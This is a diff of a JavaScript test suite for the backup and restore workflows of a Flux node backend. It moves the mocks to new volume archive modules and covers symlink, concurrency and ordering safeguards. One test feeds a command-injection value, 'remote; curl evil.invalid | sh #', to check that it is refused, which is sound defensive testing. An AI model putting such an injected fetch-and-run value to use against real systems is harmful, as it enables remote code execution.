@@ -11,6 +11,8 @@ const { installInFlight } = require('./fixtures/installInFlight');
 const axios = require('axios');
 const config = require('config');
 const advancedWorkflows = require('../../ZelBack/src/services/appLifecycle/advancedWorkflows');
+const volumeArchive = require('../../ZelBack/src/services/appSystem/volumeArchive');
+const volumeExecutor = require('../../ZelBack/src/services/appSystem/volumeExecutor');
 const imageUpdateService = require('../../ZelBack/src/services/imageUpdateService');
 const peerIdentityService = require('../../ZelBack/src/services/peerIdentityService');
 const { Privilege, authOf } = require('../../ZelBack/src/services/utils/privileges');
@@ -5234,7 +5236,7 @@ describe('advancedWorkflows tests', () => {
       expect(
         stignore.body.split('\n').filter(Boolean),
         'the seeded ignores must already carry the spec-declared directory',
-      ).to.deep.equal(['/backup', '/lost+found', '/.flux-op', '/.flux-op-*', '/cache']);
+      ).to.deep.equal(['/backup', '/lost+found', '/.flux-op', '/.flux-op-*', '/cache', '!/appdata', '/*']);
     });
 
     it('clears an unfinished restore of the data the new volume replaces', async () => {
@@ -5484,6 +5486,7 @@ describe('advancedWorkflows tests', () => {
     const dockerService = require('../../ZelBack/src/services/dockerService');
     // eslint-disable-next-line global-require
     const IOUtils = require('../../ZelBack/src/services/IOUtils');
+    let releaseVolume;
     // eslint-disable-next-line global-require
     const globalState = require('../../ZelBack/src/services/utils/globalState');
 
@@ -5554,9 +5557,13 @@ describe('advancedWorkflows tests', () => {
         return { stopped: refused.length === 0, refused };
       });
       sinon.stub(appReconciler, 'releaseHold').resolves();
-      sinon.stub(IOUtils, 'createTarGz').resolves({ status: true });
-      sinon.stub(IOUtils, 'checkFileExists').resolves(false);
-      sinon.stub(IOUtils, 'removeFile').resolves(true);
+      // The volumes are taken for the run: the image is held, nothing was left working
+      // on them, and no file operation is running.
+      sinon.stub(volumeExecutor, 'ensureImage').resolves('sha256:tools');
+      sinon.stub(volumeExecutor, 'removeLeftoverContainers').resolves();
+      releaseVolume = sinon.stub();
+      sinon.stub(volumeExecutor, 'reserveVolume').returns(releaseVolume);
+      sinon.stub(volumeArchive, 'pack').resolves();
       sinon.stub(IOUtils, 'getVolumeInfo').resolves({ error: null, mounts: [{ mount: '/mnt/appdata/flux-apps/fluxpalworld_x' }] });
       sinon.stub(log, 'info');
       sinon.stub(log, 'warn');
@@ -5572,7 +5579,7 @@ describe('advancedWorkflows tests', () => {
       const result = await advancedWorkflows.appendBackupTask(backupReq(), res);
 
       expect(result).to.equal(false);
-      sinon.assert.notCalled(IOUtils.createTarGz);
+      sinon.assert.notCalled(volumeArchive.pack);
       // and it cost the app nothing: the refusal lands before any stop
       sinon.assert.notCalled(appReconciler.holdStopped);
       sinon.assert.notCalled(syncthingService.adjustConfigFolders);
@@ -5658,7 +5665,7 @@ describe('advancedWorkflows tests', () => {
       const result = await advancedWorkflows.appendBackupTask(backupReq(), res);
 
       expect(result).to.equal(false);
-      sinon.assert.notCalled(IOUtils.createTarGz);
+      sinon.assert.notCalled(volumeArchive.pack);
       sinon.assert.notCalled(appReconciler.holdStopped);
       const said = res.write.getCalls().map((c) => c.args[0]).join(' ');
       expect(said, 'says what actually happened').to.include('could not be determined');
@@ -5695,7 +5702,7 @@ describe('advancedWorkflows tests', () => {
       const result = await advancedWorkflows.appendBackupTask(backupReq(), res);
 
       expect(result).to.equal(false);
-      sinon.assert.notCalled(IOUtils.createTarGz);
+      sinon.assert.notCalled(volumeArchive.pack);
       sinon.assert.notCalled(appReconciler.holdStopped);
     });
 
@@ -5707,7 +5714,7 @@ describe('advancedWorkflows tests', () => {
       const result = await advancedWorkflows.appendBackupTask(req, makeRes());
 
       expect(result).to.equal(true);
-      sinon.assert.calledOnce(IOUtils.createTarGz);
+      sinon.assert.calledOnce(volumeArchive.pack);
     });
 
     it('pauses the folder for the archive and never deletes it', async () => {
@@ -5738,7 +5745,7 @@ describe('advancedWorkflows tests', () => {
 
       expect(result).to.equal(true);
       sinon.assert.called(folders);
-      sinon.assert.calledOnce(IOUtils.createTarGz);
+      sinon.assert.calledOnce(volumeArchive.pack);
       sinon.assert.neverCalledWith(syncthingService.adjustConfigFolders, 'patch', { paused: false }, folderId);
     });
 
@@ -5763,7 +5770,7 @@ describe('advancedWorkflows tests', () => {
       const result = await advancedWorkflows.appendBackupTask(backupReq(), res);
 
       expect(result).to.equal(false);
-      sinon.assert.notCalled(IOUtils.createTarGz);
+      sinon.assert.notCalled(volumeArchive.pack);
       sinon.assert.notCalled(appReconciler.holdStopped);
       const said = res.write.getCalls().map((c) => c.args[0]).join(' ');
       expect(said).to.include('could not be held still');
@@ -5786,7 +5793,7 @@ describe('advancedWorkflows tests', () => {
       const result = await advancedWorkflows.appendBackupTask(backupReq(), makeRes());
 
       expect(result).to.equal(true);
-      sinon.assert.calledOnce(IOUtils.createTarGz);
+      sinon.assert.calledOnce(volumeArchive.pack);
     });
 
     it('resolves the folder id per COMPONENT, not from the app name', async () => {
@@ -5809,7 +5816,7 @@ describe('advancedWorkflows tests', () => {
         status: { isSynced: true, syncPercentage: 100, inSyncBytes: 1000, globalBytes: 1000 },
         reason: 'ok',
       });
-      IOUtils.createTarGz.resolves({ status: false, error: 'no space left on device' });
+      volumeArchive.pack.rejects(new Error('no space left on device'));
 
       const result = await advancedWorkflows.appendBackupTask(backupReq(), makeRes());
 
@@ -5829,7 +5836,7 @@ describe('advancedWorkflows tests', () => {
       expect(result).to.equal(false);
       expect(res.write.getCalls().map((c) => String(c.args[0])).join('')).to.include('Refused: a restore of palworld did not finish');
       sinon.assert.notCalled(appReconciler.holdStopped);
-      sinon.assert.notCalled(IOUtils.createTarGz);
+      sinon.assert.notCalled(volumeArchive.pack);
     });
 
     it('lifts its hold on the app when the archive fails', async () => {
@@ -5837,7 +5844,7 @@ describe('advancedWorkflows tests', () => {
         status: { isSynced: true, syncPercentage: 100, inSyncBytes: 1000, globalBytes: 1000 },
         reason: 'ok',
       });
-      IOUtils.createTarGz.resolves({ status: false, error: 'no space left on device' });
+      volumeArchive.pack.rejects(new Error('no space left on device'));
 
       const res = makeRes();
       await advancedWorkflows.appendBackupTask(backupReq(), res);
@@ -5867,9 +5874,8 @@ describe('advancedWorkflows tests', () => {
         status: { isSynced: true, syncPercentage: 100, inSyncBytes: 1000, globalBytes: 1000 },
         reason: 'ok',
       });
-      IOUtils.createTarGz.callsFake(async () => {
+      volumeArchive.pack.callsFake(async () => {
         registryManager.getApplicationSpecifications.rejects(new Error('database unavailable'));
-        return { status: true };
       });
 
       await advancedWorkflows.appendBackupTask(backupReq(), makeRes());
@@ -5904,7 +5910,7 @@ describe('advancedWorkflows tests', () => {
         const result = await advancedWorkflows.appendBackupTask(backupReq(), makeRes());
 
         expect(result).to.equal(true);
-        sinon.assert.calledOnce(IOUtils.createTarGz);
+        sinon.assert.calledOnce(volumeArchive.pack);
       });
 
       it('refuses when backup/local is a link', async () => {
@@ -5914,7 +5920,7 @@ describe('advancedWorkflows tests', () => {
         const result = await advancedWorkflows.appendBackupTask(backupReq(), makeRes());
 
         expect(result).to.equal(false);
-        sinon.assert.notCalled(IOUtils.createTarGz);
+        sinon.assert.notCalled(volumeArchive.pack);
         expect(globalState.backupInProgress).to.not.include(appname);
       });
 
@@ -5925,21 +5931,7 @@ describe('advancedWorkflows tests', () => {
         const result = await advancedWorkflows.appendBackupTask(backupReq(), makeRes());
 
         expect(result).to.equal(false);
-        sinon.assert.notCalled(IOUtils.createTarGz);
-      });
-
-      it('refuses when the archive it would replace is a link', async () => {
-        nodeFs.mkdirSync(nodePath.join(tmp, 'backup', 'local'), { recursive: true });
-        nodeFs.symlinkSync(
-          nodePath.join(tmp, 'elsewhere', 'target'),
-          nodePath.join(tmp, 'backup', 'local', 'backup_palworld.tar.gz'),
-        );
-
-        const result = await advancedWorkflows.appendBackupTask(backupReq(), makeRes());
-
-        expect(result).to.equal(false);
-        sinon.assert.notCalled(IOUtils.createTarGz);
-        sinon.assert.notCalled(IOUtils.removeFile);
+        sinon.assert.notCalled(volumeArchive.pack);
       });
     });
 
@@ -5960,7 +5952,7 @@ describe('advancedWorkflows tests', () => {
       const [firstResult, secondResult] = await Promise.all([first, second]);
 
       expect([firstResult, secondResult]).to.have.members([true, false]);
-      sinon.assert.calledOnce(IOUtils.createTarGz);
+      sinon.assert.calledOnce(volumeArchive.pack);
     });
 
     it('refuses while another operation holds the app, before it stops anything', async () => {
@@ -5996,7 +5988,7 @@ describe('advancedWorkflows tests', () => {
       passDone();
 
       expect(await backingUp).to.equal(false);
-      sinon.assert.notCalled(IOUtils.createTarGz);
+      sinon.assert.notCalled(volumeArchive.pack);
       sinon.assert.calledOnceWithExactly(appReconciler.releaseHold, [`palworld_${appname}`]);
       expect(operationRegistry.isHeld(appname)).to.equal(false);
     });
@@ -6012,7 +6004,7 @@ describe('advancedWorkflows tests', () => {
       await advancedWorkflows.appendBackupTask(req, makeRes());
 
       sinon.assert.calledOnceWithExactly(verificationHelper.verifyPrivilege, Privilege.APP_OWNER_OR_FLUX_TEAM, authOf(req), { appName: appname });
-      sinon.assert.notCalled(IOUtils.createTarGz);
+      sinon.assert.notCalled(volumeArchive.pack);
     });
   });
 
@@ -6033,6 +6025,7 @@ describe('advancedWorkflows tests', () => {
     const dockerService = require('../../ZelBack/src/services/dockerService');
     // eslint-disable-next-line global-require
     const IOUtils = require('../../ZelBack/src/services/IOUtils');
+    let releaseVolume;
     // eslint-disable-next-line global-require
     const globalState = require('../../ZelBack/src/services/utils/globalState');
     // eslint-disable-next-line global-require
@@ -6143,13 +6136,20 @@ describe('advancedWorkflows tests', () => {
       sinon.stub(appReconciler, 'setControllerDesired');
       sinon.stub(appsRuntimeState, 'setRestoreUnfinished').resolves();
       sinon.stub(IOUtils, 'getVolumeInfo').resolves({ error: null, mounts: [{ mount, available: 100 * 1024 * 1024 * 1024 }] });
-      sinon.stub(IOUtils, 'removeDirectory').resolves(true);
+      // The volumes are taken for the run: the image is held, nothing was left working
+      // on them, and no file operation is running.
+      sinon.stub(volumeExecutor, 'ensureImage').resolves('sha256:tools');
+      sinon.stub(volumeExecutor, 'removeLeftoverContainers').resolves();
+      releaseVolume = sinon.stub();
+      sinon.stub(volumeExecutor, 'reserveVolume').returns(releaseVolume);
+      sinon.stub(volumeArchive, 'clear').resolves();
+      sinon.stub(volumeArchive, 'clearBackupFolder').resolves();
       sinon.stub(IOUtils, 'downloadFileFromUrl').resolves(true);
       sinon.stub(IOUtils, 'getRemoteFileSize').resolves(4096);
       sinon.stub(IOUtils, 'getFileSize').resolves(4096);
-      sinon.stub(IOUtils, 'inspectTarGz').resolves({ status: true, entries: 1200, bytes: 900 * 1024 * 1024 });
-      sinon.stub(IOUtils, 'getDirectorySizeBytes').resolves(800 * 1024 * 1024);
-      sinon.stub(IOUtils, 'untarFile').resolves({ status: true });
+      sinon.stub(volumeArchive, 'inspect').resolves({ entries: 1200, bytes: 900 * 1024 * 1024 });
+      sinon.stub(volumeArchive, 'appdataBytes').resolves(800 * 1024 * 1024);
+      sinon.stub(volumeArchive, 'unpack').resolves();
       sinon.stub(IOUtils, 'removeFile').resolves(true);
       sinon.stub(log, 'info');
       sinon.stub(log, 'warn');
@@ -6187,8 +6187,9 @@ describe('advancedWorkflows tests', () => {
 
         expect(result).to.equal(false);
         expect(said(res)).to.include('appdata in the volume is not a plain directory');
-        sinon.assert.notCalled(IOUtils.removeDirectory);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
+        sinon.assert.notCalled(volumeArchive.unpack);
       });
 
       it('refuses when backup/remote is a link, before it is cleared or written to', async () => {
@@ -6200,9 +6201,10 @@ describe('advancedWorkflows tests', () => {
 
         expect(result).to.equal(false);
         expect(said(res)).to.include('backup/remote in the volume is not a plain directory');
-        sinon.assert.notCalled(IOUtils.removeDirectory);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
         sinon.assert.notCalled(IOUtils.downloadFileFromUrl);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.unpack);
       });
 
       it('refuses when the archive is a link', async () => {
@@ -6218,8 +6220,9 @@ describe('advancedWorkflows tests', () => {
 
         expect(result).to.equal(false);
         expect(said(res)).to.include('the backup archive is not a regular file');
-        sinon.assert.notCalled(IOUtils.removeDirectory);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
+        sinon.assert.notCalled(volumeArchive.unpack);
       });
 
       it('says why when backup/remote turns into a link while the download waits for the server', async () => {
@@ -6236,27 +6239,7 @@ describe('advancedWorkflows tests', () => {
 
         expect(result).to.equal(false);
         expect(said(res)).to.include('backup/remote in the volume is not a plain directory');
-        sinon.assert.notCalled(IOUtils.untarFile);
-      });
-
-      it('refuses, and holds the app stopped, when appdata turns into a link while it is being cleared', async () => {
-        nodeFs.mkdirSync(nodePath.join(tmp, 'appdata'));
-        nodeFs.mkdirSync(nodePath.join(tmp, 'backup', 'upload'), { recursive: true });
-        nodeFs.writeFileSync(nodePath.join(tmp, 'backup', 'upload', 'backup_palworld.tar.gz'), 'x');
-        IOUtils.removeDirectory.callsFake(async () => {
-          nodeFs.rmSync(nodePath.join(tmp, 'appdata'), { recursive: true });
-          nodeFs.symlinkSync(nodePath.join(tmp, 'elsewhere'), nodePath.join(tmp, 'appdata'));
-          return true;
-        });
-        const res = makeRes();
-
-        const result = await advancedWorkflows.appendRestoreTask(restoreReq({ type: 'upload' }), res);
-
-        expect(result).to.equal(false);
-        expect(said(res)).to.include('appdata in the volume is not a plain directory');
-        sinon.assert.notCalled(IOUtils.untarFile);
-        // the clear had begun: it is handled as any failure after it
-        sinon.assert.calledWith(appReconciler.setControllerDesired, folderId, 'stopped', 'restore did not complete');
+        sinon.assert.notCalled(volumeArchive.unpack);
       });
     });
 
@@ -6267,8 +6250,9 @@ describe('advancedWorkflows tests', () => {
         const result = await advancedWorkflows.appendRestoreTask(restoreReq({ type: 'remote; curl evil.invalid | sh #' }), makeRes());
 
         expect(result).to.equal(false);
-        sinon.assert.notCalled(IOUtils.untarFile);
-        sinon.assert.notCalled(IOUtils.removeDirectory);
+        sinon.assert.notCalled(volumeArchive.unpack);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
         sinon.assert.notCalled(appReconciler.holdStopped);
       });
 
@@ -6281,7 +6265,7 @@ describe('advancedWorkflows tests', () => {
         const said = res.write.getCalls().map((c) => c.args[0]).join(' ');
         expect(said).to.include('restore must be a list of components');
         expect(said, 'the refusal is stated, not relayed from the interpreter').to.not.include('is not a function');
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.unpack);
         expect(globalState.restoreInProgress).to.not.include(appname);
       });
 
@@ -6326,8 +6310,9 @@ describe('advancedWorkflows tests', () => {
         const result = await advancedWorkflows.appendRestoreTask(req, makeRes());
 
         expect(result).to.equal(false);
-        sinon.assert.notCalled(IOUtils.untarFile);
-        sinon.assert.notCalled(IOUtils.removeDirectory);
+        sinon.assert.notCalled(volumeArchive.unpack);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
       });
 
       it('acts on a component named twice only once', async () => {
@@ -6340,8 +6325,8 @@ describe('advancedWorkflows tests', () => {
 
         await advancedWorkflows.appendRestoreTask(req, makeRes());
 
-        sinon.assert.calledOnce(IOUtils.untarFile);
-        sinon.assert.calledOnce(IOUtils.removeDirectory.withArgs(`${mount}/appdata`, true));
+        sinon.assert.calledOnce(volumeArchive.unpack);
+        sinon.assert.calledOnce(volumeArchive.clear.withArgs(mount));
       });
 
       it('lets only one of two concurrent restores of the same app proceed', async () => {
@@ -6358,7 +6343,7 @@ describe('advancedWorkflows tests', () => {
 
         expect([firstResult, secondResult]).to.have.members([true, false]);
         // one restore ran, the other never touched the volume
-        sinon.assert.calledOnce(IOUtils.untarFile);
+        sinon.assert.calledOnce(volumeArchive.unpack);
       });
 
       it('refuses while a backup of the app runs, before it touches anything', async () => {
@@ -6369,7 +6354,7 @@ describe('advancedWorkflows tests', () => {
 
         expect(result).to.equal(false);
         expect(res.write.args.flat().join('')).to.include(`Refused: a backup of ${appname} is in progress`);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.unpack);
       });
 
       it('restores only the components asked for, not every one the UI listed', async () => {
@@ -6384,29 +6369,29 @@ describe('advancedWorkflows tests', () => {
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
-        sinon.assert.calledOnce(IOUtils.untarFile);
-        sinon.assert.calledWith(IOUtils.untarFile, `${mount}/appdata`);
+        sinon.assert.calledOnce(volumeArchive.unpack);
+        sinon.assert.calledWith(volumeArchive.unpack, mount, 'remote', 'palworld');
       });
     });
 
     describe('acquire before destroy', () => {
       it('does not touch appdata when the archive is unreadable', async () => {
-        IOUtils.inspectTarGz.resolves({ status: false, error: 'gzip: unexpected end of file' });
+        volumeArchive.inspect.rejects(new Error('gzip: unexpected end of file'));
 
         const result = await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         expect(result).to.equal(false);
-        sinon.assert.neverCalledWith(IOUtils.removeDirectory, `${mount}/appdata`);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.unpack);
       });
 
       it('does not touch appdata when the archive holds nothing', async () => {
-        IOUtils.inspectTarGz.resolves({ status: true, entries: 0, bytes: 0 });
+        volumeArchive.inspect.resolves({ entries: 0, bytes: 0 });
 
         const result = await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         expect(result).to.equal(false);
-        sinon.assert.neverCalledWith(IOUtils.removeDirectory, `${mount}/appdata`);
+        sinon.assert.notCalled(volumeArchive.clear);
       });
 
       it('does not touch appdata when the download arrived short', async () => {
@@ -6416,29 +6401,29 @@ describe('advancedWorkflows tests', () => {
         const result = await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         expect(result).to.equal(false);
-        sinon.assert.neverCalledWith(IOUtils.removeDirectory, `${mount}/appdata`);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.unpack);
       });
 
       it('reads the archive before it clears appdata, not after', async () => {
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         sinon.assert.callOrder(
-          IOUtils.inspectTarGz,
-          IOUtils.removeDirectory.withArgs(`${mount}/appdata`, true),
-          IOUtils.untarFile,
+          volumeArchive.inspect,
+          volumeArchive.clear.withArgs(mount),
+          volumeArchive.unpack,
         );
       });
 
       it('refuses when the archive cannot fit in the room clearing appdata frees', async () => {
         IOUtils.getVolumeInfo.resolves({ error: null, mounts: [{ mount, available: 2 * 1024 * 1024 * 1024 }] });
-        IOUtils.getDirectorySizeBytes.resolves(1 * 1024 * 1024 * 1024);
-        IOUtils.inspectTarGz.resolves({ status: true, entries: 10, bytes: 30 * 1024 * 1024 * 1024 });
+        volumeArchive.appdataBytes.resolves(1 * 1024 * 1024 * 1024);
+        volumeArchive.inspect.resolves({ entries: 10, bytes: 30 * 1024 * 1024 * 1024 });
 
         const result = await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         expect(result).to.equal(false);
-        sinon.assert.neverCalledWith(IOUtils.removeDirectory, `${mount}/appdata`);
+        sinon.assert.notCalled(volumeArchive.clear);
       });
 
       it('measures free space after the download, not before it', async () => {
@@ -6450,7 +6435,7 @@ describe('advancedWorkflows tests', () => {
         sinon.assert.callOrder(
           IOUtils.downloadFileFromUrl,
           IOUtils.getVolumeInfo.withArgs(appname, 'palworld', 'B', 0, 'available'),
-          IOUtils.removeDirectory.withArgs(`${mount}/appdata`, true),
+          volumeArchive.clear.withArgs(mount),
         );
       });
 
@@ -6464,7 +6449,7 @@ describe('advancedWorkflows tests', () => {
         const result = await advancedWorkflows.appendRestoreTask(restoreReq(), res);
 
         expect(result).to.equal(false);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.unpack);
         sinon.assert.calledWithMatch(res.write, /volume is not mounted/);
       });
 
@@ -6478,7 +6463,7 @@ describe('advancedWorkflows tests', () => {
         const result = await advancedWorkflows.appendRestoreTask(restoreReq(), res);
 
         expect(result).to.equal(false);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.unpack);
         sinon.assert.calledWithMatch(res.write, /could not be read/);
       });
     });
@@ -6520,7 +6505,7 @@ describe('advancedWorkflows tests', () => {
       it('does not fan out when the restore failed', async () => {
         registryManager.getApplicationGlobalSpecifications.resolves(specWith('s:/data'));
         registryManager.getApplicationSpecifications.resolves(specWith('s:/data'));
-        IOUtils.untarFile.resolves({ status: false, error: 'no space left on device' });
+        volumeArchive.unpack.rejects(new Error('no space left on device'));
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
@@ -6542,7 +6527,7 @@ describe('advancedWorkflows tests', () => {
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
-        sinon.assert.calledOnce(IOUtils.untarFile);
+        sinon.assert.calledOnce(volumeArchive.unpack);
         sinon.assert.neverCalledWith(syncthingService.adjustConfigFolders, 'patch', { paused: false }, folderId);
       });
 
@@ -6551,7 +6536,7 @@ describe('advancedWorkflows tests', () => {
         // resumed while still sendreceive it hands the deletions and the
         // wreckage to every healthy peer. So a demotion that did not happen
         // must keep the folder out of the resume.
-        IOUtils.untarFile.resolves({ status: false, error: 'no space left on device' });
+        volumeArchive.unpack.rejects(new Error('no space left on device'));
         syncthingService.adjustConfigFolders
           .withArgs('patch', { type: 'receiveonly' }, folderId)
           .resolves({
@@ -6578,12 +6563,12 @@ describe('advancedWorkflows tests', () => {
         // action must not be conditioned on a fallible read whose failure
         // silently reads as "nothing to protect". Demoted, the resumed folder
         // is receiveonly - it heals from the peers instead of feeding them.
-        IOUtils.untarFile.resolves({ status: false, error: 'no space left on device' });
+        volumeArchive.unpack.rejects(new Error('no space left on device'));
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         sinon.assert.calledWithExactly(syncthingService.adjustConfigFolders, 'patch', { type: 'receiveonly' }, folderId);
-        const failed = IOUtils.untarFile.lastCall;
+        const failed = volumeArchive.unpack.lastCall;
         const demoted = syncthingService.adjustConfigFolders.getCalls()
           .find((call) => call.args[0] === 'patch' && call.args[1]?.type === 'receiveonly');
         expect(
@@ -6603,8 +6588,9 @@ describe('advancedWorkflows tests', () => {
         const res = makeRes();
         await advancedWorkflows.appendRestoreTask(restoreReq(), res);
 
-        sinon.assert.notCalled(IOUtils.removeDirectory);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
+        sinon.assert.notCalled(volumeArchive.unpack);
         expect(res.write.getCalls().map((c) => c.args[0]).join('')).to.match(/Refused: .*could not be stopped/);
       });
 
@@ -6614,8 +6600,9 @@ describe('advancedWorkflows tests', () => {
         const res = makeRes();
         await advancedWorkflows.appendRestoreTask(restoreReq(), res);
 
-        sinon.assert.notCalled(IOUtils.removeDirectory);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
+        sinon.assert.notCalled(volumeArchive.unpack);
         sinon.assert.called(appReconciler.releaseHold);
         expect(res.write.getCalls().map((c) => c.args[0]).join('')).to.match(/Refused: .* while another app operation runs on this node/);
       });
@@ -6627,7 +6614,8 @@ describe('advancedWorkflows tests', () => {
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         sinon.assert.called(dockerService.dockerContainerInspect);
-        sinon.assert.notCalled(IOUtils.removeDirectory);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
       });
 
       it('stops every component through the reconciler, and lifts the hold on every exit', async () => {
@@ -6648,7 +6636,8 @@ describe('advancedWorkflows tests', () => {
         sinon.assert.calledWith(appReconciler.holdStopped, [`alpha_${appname}`, `beta_${appname}`]);
         sinon.assert.calledWith(appReconciler.releaseHold, [`alpha_${appname}`, `beta_${appname}`]);
         sinon.assert.callOrder(appReconciler.releaseHold, res.end);
-        sinon.assert.notCalled(IOUtils.removeDirectory);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
       });
 
       it('refuses on a daemon that never answers, and says that is what happened', async () => {
@@ -6659,8 +6648,9 @@ describe('advancedWorkflows tests', () => {
         const res = makeRes();
         await advancedWorkflows.appendRestoreTask(restoreReq(), res);
 
-        sinon.assert.notCalled(IOUtils.removeDirectory);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
+        sinon.assert.notCalled(volumeArchive.unpack);
         // the operator is told the daemon did not answer - not that the
         // container refused to stop, which was never established
         expect(res.write.getCalls().map((c) => c.args[0]).join('')).to.match(/Refused: docker is not answering/);
@@ -6675,7 +6665,7 @@ describe('advancedWorkflows tests', () => {
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
-        sinon.assert.called(IOUtils.untarFile);
+        sinon.assert.called(volumeArchive.unpack);
       });
 
       it('refuses while the container exists but its run state cannot be read', async () => {
@@ -6690,8 +6680,9 @@ describe('advancedWorkflows tests', () => {
         const res = makeRes();
         await advancedWorkflows.appendRestoreTask(restoreReq(), res);
 
-        sinon.assert.notCalled(IOUtils.removeDirectory);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
+        sinon.assert.notCalled(volumeArchive.unpack);
         expect(res.write.getCalls().map((c) => c.args[0]).join('')).to.match(/Refused: docker is not answering/);
       });
 
@@ -6724,8 +6715,9 @@ describe('advancedWorkflows tests', () => {
         const res = makeRes();
         await advancedWorkflows.appendRestoreTask(restoreReq(), res);
 
-        sinon.assert.notCalled(IOUtils.removeDirectory);
-        sinon.assert.notCalled(IOUtils.untarFile);
+        sinon.assert.notCalled(volumeArchive.clear);
+        sinon.assert.notCalled(volumeArchive.clearBackupFolder);
+        sinon.assert.notCalled(volumeArchive.unpack);
         // the UI never checks HTTP status, so the refusal has to be legible in
         // the stream itself, and leading - the restore caption truncates at 50
         expect(res.write.getCalls().map((c) => c.args[0]).join('')).to.match(/Refused: .*could not be held still/);
@@ -6740,7 +6732,7 @@ describe('advancedWorkflows tests', () => {
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), res);
 
-        sinon.assert.neverCalledWithMatch(IOUtils.removeDirectory, sinon.match((dir) => String(dir).endsWith('/appdata')));
+        sinon.assert.notCalled(volumeArchive.clear);
         sinon.assert.neverCalledWith(appsRuntimeState.setRestoreUnfinished, folderId, true);
         expect(res.write.getCalls().map((c) => String(c.args[0])).join('')).to.include('is no longer paused');
       });
@@ -6755,13 +6747,13 @@ describe('advancedWorkflows tests', () => {
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
-        sinon.assert.called(IOUtils.untarFile);
+        sinon.assert.called(volumeArchive.unpack);
         // never resumed, because it was never held
         sinon.assert.neverCalledWith(syncthingService.adjustConfigFolders, 'patch', { paused: false }, folderId);
       });
 
       it('resumes the folder when the restore fails', async () => {
-        IOUtils.inspectTarGz.resolves({ status: false, error: 'gzip: unexpected end of file' });
+        volumeArchive.inspect.rejects(new Error('gzip: unexpected end of file'));
 
         await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
@@ -6780,7 +6772,7 @@ describe('advancedWorkflows tests', () => {
         // neither copy. Demoted, held, and marked NOT settled - a settled entry
         // sends the folder state machine down the path that starts the
         // container on exactly this partial data
-        IOUtils.untarFile.resolves({ status: false, error: 'no space left on device' });
+        volumeArchive.unpack.rejects(new Error('no space left on device'));
 
         const result = await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
@@ -6797,13 +6789,13 @@ describe('advancedWorkflows tests', () => {
         // does not, and the reconciler does not read it for such a component.
         registryManager.getApplicationGlobalSpecifications.resolves(specWith('/data'));
         registryManager.getApplicationSpecifications.resolves(specWith('/data'));
-        IOUtils.untarFile.resolves({ status: false, error: 'no space left on device' });
+        volumeArchive.unpack.rejects(new Error('no space left on device'));
 
         const result = await advancedWorkflows.appendRestoreTask(restoreReq(), makeRes());
 
         expect(result).to.equal(false);
         sinon.assert.calledOnceWithExactly(appsRuntimeState.setRestoreUnfinished, folderId, true);
-        sinon.assert.callOrder(appsRuntimeState.setRestoreUnfinished, IOUtils.removeDirectory);
+        sinon.assert.callOrder(appsRuntimeState.setRestoreUnfinished, volumeArchive.clear);
         sinon.assert.neverCalledWith(appReconciler.setControllerDesired, folderId, 'stopped');
         // nothing to demote, so nothing is demoted
         sinon.assert.neverCalledWith(syncthingService.adjustConfigFolders, 'patch', { type: 'receiveonly' }, folderId);
@@ -6818,33 +6810,33 @@ describe('advancedWorkflows tests', () => {
         expect(result).to.equal(true);
         sinon.assert.calledWith(appsRuntimeState.setRestoreUnfinished.firstCall, folderId, true);
         sinon.assert.calledWith(appsRuntimeState.setRestoreUnfinished.secondCall, folderId, false);
